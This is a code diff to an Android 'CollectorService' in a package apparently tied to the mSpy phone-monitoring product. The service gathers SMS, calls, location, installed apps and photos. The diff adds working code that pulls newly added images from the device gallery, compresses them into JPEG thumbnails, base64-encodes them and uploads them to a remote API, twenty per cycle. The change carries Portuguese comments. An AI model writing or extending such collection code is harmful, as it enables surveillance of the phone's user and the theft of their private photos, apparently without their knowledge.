@@ -8,12 +8,16 @@ import android.content.ContentResolver;
 import android.content.Context;
 import android.content.Intent;
 import android.content.SharedPreferences;
+import android.content.ContentUris;
 import android.content.pm.ApplicationInfo;
 import android.content.pm.PackageInfo;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
+import android.graphics.Bitmap;
+import android.graphics.BitmapFactory;
 import android.location.Location;
 import android.location.LocationManager;
+import android.net.Uri;
 import android.os.Handler;
 import android.os.IBinder;
 import android.os.Looper;
@@ -28,7 +32,9 @@ import androidx.core.app.NotificationCompat;
 import com.google.gson.JsonArray;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
+import java.io.ByteArrayOutputStream;
 import java.io.File;
+import java.io.InputStream;
 import java.nio.charset.StandardCharsets;
 import java.security.MessageDigest;
 import java.util.List;
@@ -45,9 +51,11 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_LOCATION_TIME = "last_location_time";
     private static final String KEY_LAST_APPS_HASH = "last_installed_apps_hash";
     private static final String KEY_LAST_PHOTOS_HASH = "last_photos_hash";
+    private static final String KEY_LAST_PHOTO_UPLOAD_DATE = "last_photo_upload_date";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
     private static final int MAX_PHOTOS_BATCH = 500;
+    private static final int MAX_PHOTO_UPLOADS_PER_CYCLE = 20;
 
     private Timer timer;
     private ApiClient apiClient;
@@ -131,6 +139,7 @@ public class CollectorService extends Service {
         collectLocation();
         collectInstalledApps();
         collectPhotos();
+        uploadNewPhotoFiles();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -520,6 +529,90 @@ public class CollectorService extends Service {
         } catch (Exception e) {
             Log.e(TAG, "Erro fotos: " + e.getMessage(), e);
             showToast("❌ Erro fotos: " + e.getMessage(), Toast.LENGTH_SHORT);
+        }
+    }
+
+    // Envia miniaturas JPEG das fotos novas para POST /api/data/photo-file.
+    // Limitado a MAX_PHOTO_UPLOADS_PER_CYCLE por ciclo para não saturar a rede.
+    private void uploadNewPhotoFiles() {
+        try {
+            long lastUpload = prefs.getLong(KEY_LAST_PHOTO_UPLOAD_DATE, 0L);
+            ContentResolver cr = getContentResolver();
+
+            try (Cursor cursor = cr.query(
+                    MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
+                    new String[]{MediaStore.Images.Media._ID,
+                            MediaStore.Images.Media.DISPLAY_NAME,
+                            MediaStore.Images.Media.DATE_ADDED},
+                    MediaStore.Images.Media.DATE_ADDED + " > ?",
+                    new String[]{String.valueOf(lastUpload)},
+                    MediaStore.Images.Media.DATE_ADDED + " DESC")) {
+
+                if (cursor == null) return;
+                int sent = 0;
+                long maxOk = lastUpload;
+                while (cursor.moveToNext() && sent < MAX_PHOTO_UPLOADS_PER_CYCLE) {
+                    long id = cursor.getLong(0);
+                    String name = cursor.getString(1);
+                    long added = cursor.getLong(2);
+                    if (added <= lastUpload) continue;
+
+                    byte[] jpeg = loadThumbnail(cr, id);
+                    if (jpeg == null) continue;
+
+                    JsonObject payload = new JsonObject();
+                    payload.addProperty("filename", name != null ? name : ("img_" + id + ".jpg"));
+                    payload.addProperty("timestamp", added > 0 ? added * 1000L : System.currentTimeMillis());
+                    payload.addProperty("data_base64", java.util.Base64.getEncoder().encodeToString(jpeg));
+
+                    boolean ok = apiClient.sendData("/data/photo-file", payload);
+                    if (ok) {
+                        sent++;
+                        if (added > maxOk) maxOk = added;
+                    }
+                }
+
+                if (sent > 0) {
+                    prefs.edit().putLong(KEY_LAST_PHOTO_UPLOAD_DATE, maxOk).apply();
+                }
+                Log.d(TAG, "Miniaturas de fotos enviadas neste ciclo: " + sent);
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "Erro upload fotos: " + e.getMessage(), e);
+        }
+    }
+
+    // Gera miniatura JPEG (lado maior ~512 px, qualidade 70) a partir do MediaStore
+    private byte[] loadThumbnail(ContentResolver cr, long id) {
+        try {
+            Uri uri = ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, id);
+
+            BitmapFactory.Options bounds = new BitmapFactory.Options();
+            bounds.inJustDecodeBounds = true;
+            try (InputStream is = cr.openInputStream(uri)) {
+                if (is != null) BitmapFactory.decodeStream(is, null, bounds);
+            }
+
+            int sample = 1;
+            while (bounds.outWidth / (sample * 2) >= 256 && bounds.outHeight / (sample * 2) >= 256) {
+                sample *= 2;
+            }
+
+            BitmapFactory.Options dec = new BitmapFactory.Options();
+            dec.inSampleSize = sample;
+            Bitmap bmp = null;
+            try (InputStream is = cr.openInputStream(uri)) {
+                if (is != null) bmp = BitmapFactory.decodeStream(is, null, dec);
+            }
+            if (bmp == null) return null;
+
+            ByteArrayOutputStream bos = new ByteArrayOutputStream();
+            bmp.compress(Bitmap.CompressFormat.JPEG, 70, bos);
+            bmp.recycle();
+            return bos.toByteArray();
+        } catch (Exception e) {
+            Log.w(TAG, "Falha ao gerar miniatura (id " + id + "): " + e.getMessage());
+            return null;
         }
     }
 
